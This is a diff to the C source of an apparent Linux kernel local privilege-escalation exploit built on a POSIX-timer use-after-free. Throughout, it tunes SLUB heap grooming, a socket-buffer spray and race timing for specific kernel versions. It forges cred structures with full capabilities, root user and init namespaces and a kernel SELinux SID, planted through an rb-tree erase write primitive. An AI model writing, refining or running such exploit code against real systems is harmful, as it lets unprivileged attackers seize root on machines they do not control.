@@ -222,6 +222,30 @@ static int read_panic_on_warn(void)
     return value;
 }
 
+/*
+ * Free the next PREFILL_BATCH timers so SLUB nr_partial climbs past
+ * min_partial and the emptied victim slab is discarded to the buddy
+ * allocator instead of lingering on the partial list.  Called once per
+ * plant, before the spray is released; the 4096-timer prefill funds
+ * ~26 plants.
+ */
+static void free_prefill_batch(void)
+{
+    unsigned freed = 0;
+
+    while (freed < PREFILL_BATCH &&
+           ptimer_state()->prefill_freed < PREFILL_TIMERS)
+    {
+        unsigned i = ptimer_state()->prefill_freed++;
+
+        if (timer_delete(ptimer_state()->prefill[i]) == 0)
+            freed++;
+    }
+    if (freed)
+        ptimer_logf("[+] prefill batch freed=%u total=%u\n", freed,
+             ptimer_state()->prefill_freed);
+}
+
 struct plant_res
 {
     unsigned long long A;
@@ -279,17 +303,15 @@ static void *spray_thread(void *x)
      * Spray continuously across the exec/free window.  The victim page is
      * freed during execve (before the zombie is reaped), so one uninterrupted
      * burst is more reliable than a two-phase split that can pause in the
-     * middle of the window.  A small sleep keeps the parent's trace scan in
-     * step with the spray so it stops soon after the victim page is taken,
-     * leaving the buddy clean for the next plant.
+     * middle of the window.  No inter-write sleep: the 12000x50us phased
+     * cadence of the 6.6.118 port panics on 6.1.145.
      */
-    while (!atomic_load(&ptimer_state()->stop_spray) && w < SPRAY_PRE + SPRAY_POST)
+    while (!atomic_load(&ptimer_state()->stop_spray) && w < SPRAY_WRITES)
     {
         int k = a->sock_first + (w % a->sock_count);
 
         (void)write(ptimer_state()->pool[k][0], a->payload, SOCKBUF);
         w++;
-        usleep(50);
     }
     return NULL;
 }
@@ -353,7 +375,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
      * the slab pfn and the linear-map base now, before the exec/free, so the
      * spray is already running when the victim slab returns to the buddy.
      */
-    long n = ptimer_read_cpu(ptimer_state()->cpu, raw, 48u << 20);
+    long n = ptimer_read_cpu(ptimer_state()->cpu, raw, 20u << 20);
     unsigned long long kept[NTIMERS];
     unsigned long long V = 0, site0 = 0;
     unsigned long long vslab;
@@ -432,12 +454,8 @@ static void run_plant(unsigned long long target, int tag, int mode,
         if (mode == 2)
         {
             unsigned long long page = V & ~0x1fffULL;
-            unsigned long long *c = (unsigned long long *)(payload + off);
-            size_t blob = 0, cand[] = {0x1f00, 0x1000, 0x1800, 0x800,
-                                       0x100, 0x0};
-            int fit = 0;
 
-            if (off + 0xb8 > 0x2000)
+            if (off + ptimer_state()->cred_req_size > SOCKBUF)
             {
                 ptimer_logf("[-] plant%d fake cred spills off=%#zx; retryable\n",
                      tag, off);
@@ -448,52 +466,73 @@ static void run_plant(unsigned long long target, int tag, int mode,
                 res->retry = 1;
                 return;
             }
-            for (size_t i = 0; i < sizeof(cand) / sizeof(cand[0]); i++)
+            /*
+             * Zero the whole buffer FIRST, then fill: the previous order ran
+             * a filling slot loop and passed the buffer to build_payload,
+             * whose memset wiped every fake-cred body it had just written,
+             * leaving the planted node over zeroed fields. Upstream builds
+             * its page the same way: memset, then all slots.
+             *
+             * Every slab slot carries a self-referencing rb node plus a fake
+             * cred: the self-reference reads as RB_EMPTY_NODE, so the erase
+             * takes the single-delete path and whichever slot hosts the stale
+             * node writes target.  Field offsets come from the profile (6.1
+             * and 6.6 cred layouts differ by 8 bytes from usage onward).
+             */
+            memset(payload, 0, SOCKBUF);
+            for (unsigned k = 0;; k++)
             {
-                size_t b = cand[i];
+                size_t c = (size_t)k * ptimer_state()->timer_alloc_size +
+                           CRED_NODE_OFF;
+                unsigned long long *f;
 
-                if (b + 0x40 > 0x2000)
-                    continue;
-                if (b + 0x40 <= off || off + 0xb8 <= b)
-                {
-                    blob = b;
-                    fit = 1;
+                if (c + ptimer_state()->cred_req_size > SOCKBUF)
                     break;
-                }
+                f = (unsigned long long *)(payload + c);
+                f[0] = page + c;  /* usage|uid: self-ref = RB_EMPTY_NODE */
+                f[1] = 0;         /* gid|suid: rb_right */
+                f[2] = target;    /* sgid|euid: rb_left, erase writes node here */
+                f[3] = FAKE_EGID_FSUID; /* egid|fsuid until setresuid normalizes */
+                f[4] = 0;         /* fsgid|securebits */
+                for (int i = 0; i < 5; i++)
+                    *(unsigned long long *)(payload + c +
+                                            ptimer_state()->cred_caps_off +
+                                            8u * (unsigned)i) =
+                        ptimer_state()->fullcap;
+                *(unsigned long long *)(payload + c +
+                                        ptimer_state()->cred_security_off) =
+                    page + ptimer_state()->fake_tsec_off;
+                *(unsigned long long *)(payload + c + ptimer_state()->cred_user_off) =
+                    ptimer_state()->image_base + ptimer_state()->root_user_off +
+                    ptimer_state()->slide;
+                *(unsigned long long *)(payload + c + ptimer_state()->cred_user_ns_off) =
+                    ptimer_state()->image_base + ptimer_state()->init_user_ns_off +
+                    ptimer_state()->slide;
+                *(unsigned long long *)(payload + c + ptimer_state()->cred_ucounts_off) =
+                    ptimer_state()->image_base + ptimer_state()->init_ucounts_off +
+                    ptimer_state()->slide;
+                *(unsigned long long *)(payload + c + ptimer_state()->cred_groups_off) =
+                    ptimer_state()->image_base + ptimer_state()->init_groups_off +
+                    ptimer_state()->slide;
             }
-            if (!fit)
-            {
-                kill(T, SIGKILL);
-                waitpid(T, NULL, 0);
-                free(payload);
-                payload = NULL;
-                res->retry = 1;
-                return;
-            }
-            build_payload(payload, off, V + 0x78, target);
-            /* c[0]=A (usage), c[1]=uid/gid will be dirtied by rb erase,
-             * c[2]=suid/sgid = target, both fixed by later zero plants. */
-            c[3] = 0; /* euid/egid */
-            c[4] = 0; /* fsuid/fsgid */
-            c[5] = 0; /* securebits */
-            for (int i = 6; i <= 10; i++)
-                c[i] = ptimer_state()->fullcap; /* inh/prm/eff/bset/ambient */
-            *(unsigned long long *)(payload + off + 0x80) =
-                page + blob; /* security */
-            *(unsigned long long *)(payload + off + 0x88) =
-                ptimer_state()->image_base + ptimer_state()->root_user_off + ptimer_state()->slide;
-            *(unsigned long long *)(payload + off + 0x90) =
-                ptimer_state()->image_base + ptimer_state()->init_user_ns_off + ptimer_state()->slide;
-            *(unsigned long long *)(payload + off + 0x98) =
-                ptimer_state()->image_base + ptimer_state()->init_ucounts_off + ptimer_state()->slide;
-            *(unsigned long long *)(payload + off + 0xa0) =
-                ptimer_state()->image_base + ptimer_state()->init_groups_off + ptimer_state()->slide;
-            *(unsigned int *)(payload + blob + SELINUX_BLOB_OFF) =
+            *(unsigned int *)(payload + ptimer_state()->fake_tsec_off +
+                              ptimer_state()->selinux_blob_off) =
                 SELINUX_SID_KERNEL;
-            *(unsigned int *)(payload + blob + SELINUX_BLOB_OFF + 4) =
+            *(unsigned int *)(payload + ptimer_state()->fake_tsec_off +
+                              ptimer_state()->selinux_blob_off + 4) =
                 SELINUX_SID_KERNEL;
-            ptimer_logf("[+] plant%d fake cred off=%#zx blob=%#zx sec=%#llx\n",
-                 tag, off, blob, page + blob);
+            /* The stale node itself, written last so it stays correct even
+             * when the victim slot is not slot-stride aligned: self
+             * parent_color (black), rb_right 0, rb_left target.  rb_erase's
+             * left-only path runs tmp->__rb_parent_color = pc, planting the
+             * node address into target — the fake cred body IS the node
+             * content.  build_payload is deliberately not called here: its
+             * memset would wipe the slot bodies again. */
+            *(unsigned long long *)(payload + off + 0x00) = V + 0x78;
+            *(unsigned long long *)(payload + off + 0x08) = 0;
+            *(unsigned long long *)(payload + off + 0x10) = target;
+            ptimer_logf("[+] plant%d fake cred off=%#zx tsec=%#llx\n",
+                 tag, off, page + ptimer_state()->fake_tsec_off);
         }
         else
         {
@@ -527,7 +566,10 @@ static void run_plant(unsigned long long target, int tag, int mode,
      * Start the spray before releasing the race: the victim page is freed
      * during execve, before the target reaps as a zombie, so waiting for the
      * zombie would miss the free window and lose the page to other callers.
+     * The prefill batch frees first: they push the emptied victim slab out
+     * of the SLUB partial list into the buddy allocator ahead of the burst.
      */
+    free_prefill_batch();
     atomic_store(&ptimer_state()->burst, 1);
     if (ptimer_state()->timer_go_w >= 0)
     {
@@ -586,7 +628,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
     {
         for (int cpu = 0; cpu < 8 && !hit; cpu++)
         {
-            long m = ptimer_read_fd(ptimer_state()->rawfd[cpu], raw, 32u << 20);
+            long m = ptimer_read_fd(ptimer_state()->rawfd[cpu], raw, 20u << 20);
 
             if (m <= 0)
                 continue;
@@ -611,7 +653,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
     ptimer_trace_stop();
     for (int cpu = 0; cpu < 8 && !hit; cpu++)
     {
-        long m = ptimer_read_fd(ptimer_state()->rawfd[cpu], raw, 32u << 20);
+        long m = ptimer_read_fd(ptimer_state()->rawfd[cpu], raw, 20u << 20);
 
         if (m > 0 && ptimer_scan_page_alloc_ours(raw, (size_t)m, slab_pfn))
             hit = 1;
@@ -639,11 +681,6 @@ static void run_plant(unsigned long long target, int tag, int mode,
 uint64_t ptimer_slide(void)
 {
     return ptimer_state()->slide;
-}
-
-uint64_t ptimer_last_plant(void)
-{
-    return ptimer_state()->last_plant;
 }
 
 int ptimer_retain_pages(void)
